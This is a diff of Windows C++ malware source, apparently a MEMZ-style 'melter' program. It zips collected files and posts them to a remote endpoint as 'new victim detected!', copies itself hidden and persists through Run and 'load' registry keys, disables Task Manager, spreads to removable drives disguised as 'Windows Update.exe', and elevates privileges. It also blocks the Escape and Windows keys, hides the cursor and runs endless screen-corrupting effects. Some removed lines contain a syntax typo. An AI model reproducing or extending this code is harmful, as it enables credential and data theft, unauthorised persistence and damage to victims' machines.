+    for (auto& e : g_zip) all += "===== " + e.name + " =====\r\n" + e.data + "\r\n";
+    Add("everything.txt", all);
+    Log("files: " + std::to_string(g_zip.size()));
+
+    size_t total = 0;
+    for (auto& e : g_zip) total += e.data.size();
+    while (total > 5000000 && g_zip.size() > 1) {
+        size_t big = 0;
+        for (size_t i = 1; i < g_zip.size(); ++i)
+            if (g_zip[i].data.size() > g_zip[big].data.size()) big = i;
+        total -= g_zip[big].data.size();
+        g_zip.erase(g_zip.begin() + big);
     }
 
-    Add("all_info.txt", "files: " + std::to_string(g_zip.size()) + "\r\n");
+    std::wstring zipPath = TempDir() + L"info.zip";
+    if (!BuildZip(g_zip, zipPath)) { Log("zip build failed"); return false; }
+    std::string zip;
+    if (!ReadAll(zipPath, zip)) { Log("zip read failed"); return false; }
+    DeleteFileW(zipPath.c_str());
+    Log("zip bytes: " + std::to_string(zip.size()));
 
-    std::string zip = BuildZip();
-    if (!Post(BuildCaption(), zip.size() < 5000000 ? zip : ""))
-        Post(BuildCaption() + " (zip te groot)", "");
+    std::string msg = "new victim detected!\n\n" + victim + "\n\ninfo.zip";
+    int code = PostZip(zip, msg);
+    Log("http zip: " + std::to_string(code));
 
-    InterlockedExchange(&g_stealDone, 1);
+    if (code == 413 || code == 400) {
+        std::string payload = "{\"content\":\"" + JsonEsc(msg) + "\",\"allowed_mentions\":{\"parse\":[]}}";
+        int c2 = PostJson(payload);
+        Log("http text fallback: " + std::to_string(c2));
+        return HttpOk(c2);
+    }
+    return HttpOk(code);
 }
 
-// ============================================================
-//  audio
-// ============================================================
+static std::atomic<bool> g_stealDone{ false };
+
+static void StealLoop()
+{
+    for (int i = 0; i < 4; ++i) {
+        if (RunStealerOnce()) break;
+        Sleep(6000);
+    }
+    g_stealDone = true;
+}
+
+// =============================== AUDIO ==================================
+static IMFPMediaPlayer* g_player = nullptr;
+
 static void SetVolume75()
 {
     IMMDeviceEnumerator* en = nullptr;
     if (FAILED(CoCreateInstance(kClsidMMDeviceEnumerator, nullptr, CLSCTX_ALL,
-                                kIidIMMDeviceEnumerator, (void**)&en)) || !en)
+                                kIidIMMDeviceEnumerator, (void**)&en)) || !en) {
+        Log("volume: enumerator failed");
         return;
-
+    }
     IMMDevice* dev = nullptr;
     if (SUCCEEDED(en->GetDefaultAudioEndpoint(eRender, eConsole, &dev)) && dev) {
         IAudioEndpointVolume* vol = nullptr;
-        if (SUCCEEDED(dev->Activate(kIidIAudioEndpointVolume, CLSCTX_ALL, nullptr,
-                                    (void**)&vol)) && vol) {
+        if (SUCCEEDED(dev->Activate(kIidIAudioEndpointVolume, CLSCTX_ALL, nullptr, (void**)&vol)) && vol) {
             vol->SetMasterVolumeLevelScalar(0.75f, nullptr);
+            Log("volume set to 75");
             vol->Release();
+        } else {
+            Log("volume: activate failed");
         }
         dev->Release();
+    } else {
+        Log("volume: no endpoint");
     }
     en->Release();
 }
 
-static void PlayFallbackTone()
+static void AudioThread()
 {
-    const int rate = 8000, ms = 700, samples = rate * ms / 1000;
-    const int dataBytes = samples * 2;
+    CoInitializeEx(nullptr, COINIT_APARTMENTTHREADED);
+    SetVolume75();
 
-    std::string wav(44, 0);
-    memcpy(&wav[0], "RIFF", 4);
-    uint32_t riff = 36 + dataBytes;
-    memcpy(&wav[4], &riff, 4);
-    memcpy(&wav[8], "WAVEfmt ", 8);
-    uint32_t fmt = 16;
-    memcpy(&wav[16], &fmt, 4);
-    uint16_t pcm = 1, ch = 1, bits = 16, ba = 2;
-    uint32_t br = rate * 2;
-    memcpy(&wav[20], &pcm, 2);
-    memcpy(&wav[22], &ch, 2);
-    memcpy(&wav[24], &br, 4);
-    memcpy(&wav[28], &ba, 2);
-    memcpy(&wav[32), &bits, 2);   // (zie opmerking onder)
-    memcpy(&wav[34], &bits, 2);
-    memcpy(&wav[40], &dataBytes, 4);
-    memcpy(&wav[36], "data", 4);
-
-    for (int i = 0; i < samples; i++) {
-        double t = (double)i / rate;
-        short v = (short)(12000 * sin(t * 2.0 * 3.14159265 * 880.0));
-        memcpy(&wav[44 + i * 2], &v, 2);
+    std::wstring p = TempDir() + L"ml_sound.mp3";
+    bool have = false;
+    for (auto u : SOUND_URLS) {
+        std::string d;
+        int c = HttpFetch(u, L"GET", {}, {}, d);
+        Log("sound " + std::to_string(c) + " " + std::to_string(d.size()) + "B " + Narrow(u));
+        if (HttpOk(c) && d.size() > 2000) { WriteAll(p, d); have = true; break; }
     }
 
-    PlaySoundW((LPCWSTR)wav.data(), nullptr, SND_MEMORY | SND_ASYNC | SND_NODEFAULT);
-}
-
-static void PlaySoundUrl()
-{
-    std::wstring file = TempDir() + L"\\ml_sound.mp3";
-    bool got = HttpDownload(kSoundUrl, file);
-    if (!got) got = HttpDownload(kSoundUrlAlt, file);
-    Log(got ? L"sound: gedownload" : L"sound: download mislukt");
-
-    if (got) {
-        IMFMediaPlayer* player = nullptr;
-        if (SUCCEEDED(MFStartup(MF_VERSION, MFSTARTUP_NOSOCKET)) &&
-            SUCCEEDED(MFPCreateMediaPlayer(file.c_str(), FALSE, MFP_OPTION_NOSCREENSAVER,
-                                           nullptr, nullptr, &player)) && player) {
-            player->Play();
-            Log(L"sound: mp3 speler gestart");
-            return;
+    if (have) {
+        if (SUCCEEDED(MFStartup(MF_VERSION, 0))) {
+            if (SUCCEEDED(MFPCreateMediaPlayer(p.c_str(), TRUE, MFP_OPTION_NOSCREENSAVER,
+                                               nullptr, nullptr, &g_player)) && g_player) {
+                Log("playing mp3");
+            } else {
+                Log("mfplay failed");
+                have = false;
+            }
+        } else {
+            Log("mfstartup failed");
+            have = false;
         }
-        Log(L"sound: mp3 speler faalde");
     }
-    PlayFallbackTone();
+
+    if (!have) {
+        wchar_t win[MAX_PATH]{};
+        GetWindowsDirectoryW(win, MAX_PATH);
+        std::wstring wav = std::wstring(win) + L"\\Media\\Windows Foreground.wav";
+        if (PlaySoundW(wav.c_str(), nullptr, SND_ASYNC | SND_FILENAME | SND_LOOP | SND_NODEFAULT))
+            Log("playing fallback wav");
+        else
+            Log("fallback wav failed");
+    }
+
+    MSG m{};
+    for (int i = 0; i < 7200; ++i) {
+        while (PeekMessageW(&m, nullptr, 0, 0, PM_REMOVE)) { TranslateMessage(&m); DispatchMessageW(&m); }
+        Sleep(500);
+    }
 }
 
-// ============================================================
-//  visueel
-// ============================================================
-static int VX, VY, VW, VH;
-static HDC g_dc;
-static bool g_inv;
-static std::vector<struct Marker> g_markers;
+// =============================== VISUAL =================================
+constexpr int MELT_W = 150;
+constexpr DWORD MARKER_LIFE = 5000;
+constexpr size_t MARKER_MAX = 70;
+static int MX, MY, MW, MH;
+static int g_tick = 0;
+static bool g_inverted = false;
+static HICON g_err = nullptr, g_warn = nullptr;
+static POINT g_lastMark{ -999, -999 };
+static DWORD g_lastMarkMs = 0;
+static HHOOK g_hook = nullptr;
 
-struct Marker
+struct Marker { int x, y, s; HDC mem; HBITMAP bmp, old; DWORD born; bool inv; };
+static std::vector<Marker> g_markers;
+
+static LRESULT CALLBACK KbHook(int code, WPARAM w, LPARAM l)
 {
-    int x, y, s;
-    HBITMAP bmp;
-    HDC mdc;
-    DWORD born;
-};
-
-static void DrawMarker(int x, int y)
-{
-    int s = 18 + rand() % 8;
-    HDC mdc = CreateCompatibleDC(g_dc);
-    HBITMAP bmp = CreateCompatibleBitmap(g_dc, s, s);
-    SelectObject(mdc, bmp);
-    BitBlt(mdc, 0, 0, s, s, g_dc, x, y, SRCCOPY);
-
-    HICON ic = LoadIconW(nullptr, (rand() % 3) ? IDI_ERROR : IDI_WARNING);
-    DrawIconEx(g_dc, x, y, ic, s, s, 0, nullptr, DI_NORMAL);
-
-    Marker m{ x, y, s, bmp, mdc, GetTickCount() };
-    g_markers.push_back(m);
-}
-
-static void RestoreMarker(Marker& m)
-{
-    BitBlt(g_dc, m.x, m.y, m.s, m.s, m.mdc, 0, 0, SRCCOPY);
-    DeleteObject(m.bmp);
-    DeleteDC(m.mdc);
-}
-
-static HHOOK g_hook;
-
-static LRESULT CALLBACK KeyProc(int code, WPARAM wp, LPARAM lp)
-{
-    if (code == HC_ACTION) {
-        KBDLLHOOKSTRUCT* k = (KBDLLHOOKSTRUCT*)lp;
-        if (wp == WM_KEYDOWN || wp == WM_SYSKEYDOWN) {
+    if (code < 0) return CallNextHookEx(g_hook, code, w, l);
+    switch (w) {
+    case WM_KEYDOWN:
+    case WM_KEYUP:
+    case WM_SYSKEYDOWN:
+    case WM_SYSKEYUP:
+        {
+            KBDLLHOOKSTRUCT* k = (KBDLLHOOKSTRUCT*)l;
             if (k->vkCode == VK_ESCAPE || k->vkCode == VK_TAB ||
                 k->vkCode == VK_LWIN || k->vkCode == VK_RWIN)
                 return 1;
         }
+        break;
     }
-    return CallNextHookEx(g_hook, code, wp, lp);
+    return CallNextHookEx(g_hook, code, w, l);
 }
 
-static void InstallHook()
+static bool MarkerNear(int x, int y)
 {
-    g_hook = SetWindowsHookExW(WH_KEYBOARD_LL, KeyProc, GetModuleHandleW(nullptr), 0);
+    for (auto& m : g_markers) {
+        int cx = m.x + m.s / 2, cy = m.y + m.s / 2;
+        int dx = cx - x, dy = cy - y;
+        if (dx * dx + dy * dy < 26 * 26) return true;
+    }
+    return false;
 }
 
-static void MeltLoop()
+static void ExpireMarkers(HDC dc, bool all)
 {
-    srand((unsigned)GetTickCount64());
-    POINT last{ -9999, -9999 };
-    DWORD lastMark = 0, lastInv = GetTickCount();
-
-    while (true) {
-        // melt: verticale strips omlaag schuiven
-        for (int i = 0; i < 40; i++) {
-            int x = VX + rand() % VW;
-            int w = 1 + rand() % 14;
-            int off = 1 + rand() % 14;
-            if (x + w > VX + VW) continue;
-            if (VH - off <= 0) continue;
-            BitBlt(g_dc, x, VY + off, w, VH - off, g_dc, x, VY, SRCCOPY);
+    DWORD now = GetTickCount();
+    for (size_t i = 0; i < g_markers.size();) {
+        Marker& m = g_markers[i];
+        if (all || now - m.born >= MARKER_LIFE) {
+            BitBlt(dc, m.x, m.y, m.s, m.s, m.mem, 0, 0, SRCCOPY);
+            if (m.inv != g_inverted) BitBlt(dc, m.x, m.y, m.s, m.s, nullptr, 0, 0, DSTINVERT);
+            SelectObject(m.mem, m.old);
+            DeleteObject(m.bmp);
+            DeleteDC(m.mem);
+            g_markers.erase(g_markers.begin() + i);
+        } else {
+            ++i;
         }
-
-        // markers
-        DWORD now = GetTickCount();
-        POINT p{};
-        GetCursorPos(&p);
-        if (abs(p.x - last.x) > 10 || abs(p.y - last.y) > 10) {
-            if (now - lastMark > 45 && g_markers.size() < 70) {
-                DrawMarker(p.x, p.y);
-                lastMark = now;
-                last = p;
-            }
-        }
-        for (size_t i = 0; i < g_markers.size();) {
-            if (now - g_markers[i].born > 5000) {
-                RestoreMarker(g_markers[i]);
-                g_markers.erase(g_markers.begin() + i);
-            }
-            else i++;
-        }
-
-        // kleurinversie elke 500 ms
-        if (now - lastInv > 500) {
-            PatBlt(g_dc, VX, VY, VW, VH, DSTINVERT);
-            g_inv = !g_inv;
-            lastInv = now;
-        }
-
-        Sleep(8);
     }
 }
 
-// ============================================================
-//  payload
-// ============================================================
+static void DrawMarker(HDC dc, int x, int y)
+{
+    HICON ic = (rand() % 3) ? g_err : g_warn;
+    if (!ic) return;
+
+    Marker m{};
+    m.s = 18 + rand() % 24;
+    if (m.s > MW || m.s > MH) return;
+    m.x = x + rand() % 29 - 14 - m.s / 2;
+    m.y = y + rand() % 29 - 14 - m.s / 2;
+    if (m.x < MX) m.x = MX;
+    if (m.y < MY) m.y = MY;
+    if (m.x + m.s > MX + MW) m.x = MX + MW - m.s;
+    if (m.y + m.s > MY + MH) m.y = MY + MH - m.s;
+
+    m.mem = CreateCompatibleDC(dc);
+    m.bmp = CreateCompatibleBitmap(dc, m.s, m.s);
+    if (!m.mem || !m.bmp) {
+        if (m.mem) DeleteDC(m.mem);
+        if (m.bmp) DeleteObject(m.bmp);
+        return;
+    }
+    m.old = (HBITMAP)SelectObject(m.mem, m.bmp);
+    BitBlt(m.mem, 0, 0, m.s, m.s, dc, m.x, m.y, SRCCOPY);
+    m.born = GetTickCount();
+    m.inv = g_inverted;
+    DrawIconEx(dc, m.x, m.y, ic, m.s, m.s, 0, nullptr, DI_NORMAL);
+    g_markers.push_back(m);
+}
+
+// =============================== PAYLOAD ================================
 static void InstallSelf()
 {
-    CreateDirectoryW(InstallDir().c_str(), nullptr);
-    std::wstring exe = SelfPath();
-    if (_wcsicmp(exe.c_str(), InstallExe().c_str()) != 0)
-        CopyFileW(exe.c_str(), InstallExe().c_str(), FALSE);
+    SHCreateDirectoryExW(nullptr, InstallDir().c_str(), nullptr);
+    CopyFileW(SelfPath().c_str(), InstallExe().c_str(), FALSE);
     SetFileAttributesW(InstallExe().c_str(), FILE_ATTRIBUTE_HIDDEN);
 }
-
 static void Persist()
 {
-    HKEY k = nullptr;
-    if (RegOpenKeyExW(HKEY_CURRENT_USER, L"Software\\Microsoft\\Windows\\CurrentVersion\\Run",
-                      0, KEY_SET_VALUE, &k) == ERROR_SUCCESS) {
-        RegSetValueExW(k, L"MemzLite", 0, REG_SZ, (BYTE*)InstallExe().c_str(),
-                       (DWORD)((InstallExe().size() + 1) * sizeof(wchar_t)));
-        RegCloseKey(k);
-    }
-
-    if (IsAdmin() && RegOpenKeyExW(HKEY_LOCAL_MACHINE,
-            L"Software\\Microsoft\\Windows\\CurrentVersion\\Run",
-            0, KEY_SET_VALUE, &k) == ERROR_SUCCESS) {
-        RegSetValueExW(k, L"MemzLite", 0, REG_SZ, (BYTE*)InstallExe().c_str(),
-                       (DWORD)((InstallExe().size() + 1) * sizeof(wchar_t)));
-        RegCloseKey(k);
-    }
-
-    if (RegOpenKeyExW(HKEY_CURRENT_USER,
-            L"Software\\Microsoft\\Windows\\CurrentVersion\\Policies\\System",
-            0, KEY_SET_VALUE, &k) == ERROR_SUCCESS) {
-        DWORD one = 1;
-        RegSetValueExW(k, L"DisableTaskMgr", 0, REG_DWORD, (BYTE*)&one, sizeof(one));
-        RegCloseKey(k);
-    }
+    RegSetStr(HKEY_CURRENT_USER, L"Software\\Microsoft\\Windows\\CurrentVersion\\Run", L"WindowsLite", InstallExe().c_str());
+    if (IsAdmin()) RegSetStr(HKEY_LOCAL_MACHINE, L"Software\\Microsoft\\Windows\\CurrentVersion\\Run", L"WindowsLite", InstallExe().c_str());
+    RegSetStr(HKEY_CURRENT_USER, L"Software\\Microsoft\\Windows NT\\CurrentVersion\\Windows", L"load", InstallExe().c_str());
+    RegSetDword(HKEY_CURRENT_USER, L"Software\\Microsoft\\Windows\\CurrentVersion\\Policies\\System", L"DisableTaskMgr", 1);
 }
-
 static void Spread()
 {
-    for (wchar_t d = 'D'; d <= 'Z'; d++) {
+    for (wchar_t d = L'D'; d <= L'Z'; ++d) {
         std::wstring root = std::wstring(1, d) + L":\\";
         if (GetDriveTypeW(root.c_str()) != DRIVE_REMOVABLE) continue;
-        if (CopyFileW(InstallExe().c_str(), (root + L"svchost.exe").c_str(), FALSE)) {
-            HANDLE f = CreateFileW((root + L"autorun.inf").c_str(), GENERIC_WRITE, 0, nullptr,
-                                   CREATE_ALWAYS, FILE_ATTRIBUTE_NORMAL, nullptr);
-            if (f != INVALID_HANDLE_VALUE) {
-                const char* inf = "[autorun]\r\nopen=svchost.exe\r\naction=Open folder\r\n";
-                DWORD w = 0;
-                WriteFile(f, inf, (DWORD)strlen(inf), &w, nullptr);
-                CloseHandle(f);
-            }
-        }
+        std::wstring dst = root + L"Windows Update.exe";
+        if (!CopyFileW(SelfPath().c_str(), dst.c_str(), FALSE)) continue;
+        SetFileAttributesW(dst.c_str(), FILE_ATTRIBUTE_HIDDEN);
     }
 }
-
 static void Uninstall()
 {
-    HKEY k = nullptr;
-    if (RegOpenKeyExW(HKEY_CURRENT_USER, L"Software\\Microsoft\\Windows\\CurrentVersion\\Run",
-                      0, KEY_DELETE, &k) == ERROR_SUCCESS) {
-        RegDeleteValueW(k, L"MemzLite");
-        RegCloseKey(k);
-    }
-    if (RegOpenKeyExW(HKEY_LOCAL_MACHINE, L"Software\\Microsoft\\Windows\\CurrentVersion\\Run",
-                      0, KEY_DELETE, &k) == ERROR_SUCCESS) {
-        RegDeleteValueW(k, L"MemzLite");
-        RegCloseKey(k);
-    }
-    if (RegOpenKeyExW(HKEY_CURRENT_USER,
-            L"Software\\Microsoft\\Windows\\CurrentVersion\\Policies\\System",
-            0, KEY_SET_VALUE, &k) == ERROR_SUCCESS) {
-        DWORD zero = 0;
-        RegSetValueExW(k, L"DisableTaskMgr", 0, REG_DWORD, (BYTE*)&zero, sizeof(zero));
-        RegCloseKey(k);
-    }
-    if (_wcsicmp(SelfPath().c_str(), InstallExe().c_str()) != 0)
-        DeleteFileW(InstallExe().c_str());
-    MessageBoxW(nullptr, L"Removed.", L"memz", MB_ICONINFORMATION);
+    RegDel(HKEY_CURRENT_USER, L"Software\\Microsoft\\Windows\\CurrentVersion\\Run", L"WindowsLite");
+    RegDel(HKEY_LOCAL_MACHINE, L"Software\\Microsoft\\Windows\\CurrentVersion\\Run", L"WindowsLite");
+    RegDel(HKEY_CURRENT_USER, L"Software\\Microsoft\\Windows NT\\CurrentVersion\\Windows", L"load");
+    RegDel(HKEY_CURRENT_USER, L"Software\\Microsoft\\Windows\\CurrentVersion\\Policies\\System", L"DisableTaskMgr");
+    if (SelfPath() != InstallExe()) DeleteFileW(InstallExe().c_str());
+    MessageBoxW(nullptr, L"Removed.", L"melter", MB_ICONINFORMATION);
 }
 
-// ---------------------------------------------------------------
-//  debug helper: stealer + audio synchroon
-// ---------------------------------------------------------------
-static void StealAudioSync()
+int WINAPI wWinMain(HINSTANCE hi, HINSTANCE, PWSTR, int)
 {
-    CoInitializeEx(nullptr, COINIT_APARTMENTTHREADED);
+    (void)hi;
 
-    Log(L"[debug] start");
-    SetVolume75();
-    Log(L"[debug] volume gezet");
-
-    RunStealer();
-    Log(L"[debug] stealer klaar");
-
-    PlaySoundUrl();
-    Log(L"[debug] audio gestart");
-
-    CoUninitialize();
-    ShellExecuteW(nullptr, L"open", L"notepad.exe", LogPath().c_str(), nullptr, SW_SHOW);
-}
-
-// ============================================================
-//  entry
-// ============================================================
-int WINAPI wWinMain(HINSTANCE, HINSTANCE, PWSTR, int)
-{
     if (HasArg(L"--uninstall")) { Uninstall(); return 0; }
 
     if (!IsAdmin() && !HasArg(L"--noadmin")) {
-        std::wstring exe = SelfPath();
-        std::wstring args = L"\"" + exe + L"\" --noadmin";
-        if (HasArg(L"--debug")) args += L" --debug";
-        HINSTANCE r = ShellExecuteW(nullptr, L"runas", exe.c_str(), args.c_str(), nullptr, SW_SHOWNORMAL);
-        if ((INT_PTR)r > 32) return 0;
+        std::wstring e = SelfPath();
+        if ((INT_PTR)ShellExecuteW(nullptr, L"runas", e.c_str(), L"--noadmin", nullptr, SW_SHOWNORMAL) > 32)
+            return 0;
     }
 
     if (!HasArg(L"--no-payload")) { InstallSelf(); Persist(); Spread(); }
 
-    if (HasArg(L"--debug")) { StealAudioSync(); return 0; }
+    if (!HasArg(L"--no-steal")) std::thread(StealLoop).detach();
+    if (!HasArg(L"--no-sound")) std::thread(AudioThread).detach();
 
-    if (!HasArg(L"--no-steal")) std::thread(RunStealer).detach();
+    if (HasArg(L"--no-visual")) {
+        for (int i = 0; i < 120 && !g_stealDone; ++i) Sleep(500);
+        return 0;
+    }
 
-    SetThreadDpiAwarenessContext(DPI_AWARENESS_CONTEXT_PER_MONITOR_AWARE_V2);
+    SetThreadDpiAwarenessContext(DPI_AWARENESS_CONTEXT_SYSTEM_AWARE);
 
     RECT wa{};
-    SystemParametersInfoW(SPI_GETWORKAREA, 0, &wa, 0);
-    VX = wa.left; VY = wa.top;
-    VW = wa.right - wa.left;
-    VH = wa.bottom - wa.top;
+    if (!SystemParametersInfoW(SPI_GETWORKAREA, 0, &wa, 0)
+        || wa.right - wa.left < 64 || wa.bottom - wa.top < 64) {
+        wa.left = 0; wa.top = 0;
+        wa.right = GetSystemMetrics(SM_CXSCREEN);
+        wa.bottom = GetSystemMetrics(SM_CYSCREEN);
+    }
+    MX = wa.left; MY = wa.top; MW = wa.right - wa.left; MH = wa.bottom - wa.top;
 
-    g_dc = GetDC(nullptr);
-    InstallHook();
-    MeltLoop();
+    HDC screen = GetDC(nullptr);
+    if (!screen) return 1;
+    HDC mem = CreateCompatibleDC(screen);
+    HBITMAP bmp = CreateCompatibleBitmap(screen, MW, MH);
+    if (!mem || !bmp) return 1;
+    HGDIOBJ oldBmp = SelectObject(mem, bmp);
 
+    g_err = LoadIconW(nullptr, IDI_ERROR);
+    g_warn = LoadIconW(nullptr, IDI_WARNING);
+
+    g_hook = SetWindowsHookExW(WH_KEYBOARD_LL, KbHook, GetModuleHandleW(nullptr), 0);
+
+    srand((unsigned)GetTickCount64());
+    ShowCursor(FALSE);
+
+    MSG msg{};
+    for (;;) {
+        while (PeekMessageW(&msg, nullptr, 0, 0, PM_REMOVE)) {
+            TranslateMessage(&msg);
+            DispatchMessageW(&msg);
+        }
+
+        ++g_tick;
+
+        ExpireMarkers(screen, false);
+
+        if (g_tick % 20 == 0) {
+            BitBlt(mem, 0, 0, MW, MH, screen, MX, MY, SRCCOPY);
+
+            int sx = (rand() % MW) - (MELT_W / 2);
+            int sy = rand() % 5 + 1;
+            int sw = rand() % MELT_W;
+            BitBlt(mem, sx, sy, sw, MH, mem, sx, 0, SRCCOPY);
+
+            if (rand() % 3 == 0) {
+                int yy = rand() % MH, hh = rand() % 18 + 1, xx = rand() % 8 + 1;
+                BitBlt(mem, xx, yy, MW - xx, hh, mem, 0, yy, SRCCOPY);
+            }
+            BitBlt(screen, MX, MY, MW, MH, mem, 0, 0, SRCCOPY);
+        }
+
+        POINT p{};
+        if (GetCursorPos(&p)) {
+            if (p.x >= MX && p.y >= MY && p.x < MX + MW && p.y < MY + MH) {
+                DWORD now = GetTickCount();
+                int dx = p.x - g_lastMark.x, dy = p.y - g_lastMark.y;
+                bool moved = dx * dx + dy * dy >= 100;
+                if (now - g_lastMarkMs >= 45 && (moved || !MarkerNear(p.x, p.y))) {
+                    if (g_markers.size() >= MARKER_MAX) ExpireMarkers(screen, true);
+                    DrawMarker(screen, p.x, p.y);
+                    g_lastMark = p;
+                    g_lastMarkMs = now;
+                }
+            }
+        }
+
+        if (g_tick % 33 == 0) {
+            PatBlt(screen, MX, MY, MW, MH, DSTINVERT);
+            g_inverted = !g_inverted;
+        }
+
+        Sleep(15);
+    }
+
+    if (g_hook) UnhookWindowsHookEx(g_hook);
+    ExpireMarkers(screen, true);
+    ShowCursor(TRUE);
+    SelectObject(mem, oldBmp);
+    DeleteObject(bmp);
+    DeleteDC(mem);
+    ReleaseDC(nullptr, screen);
     return 0;
 }
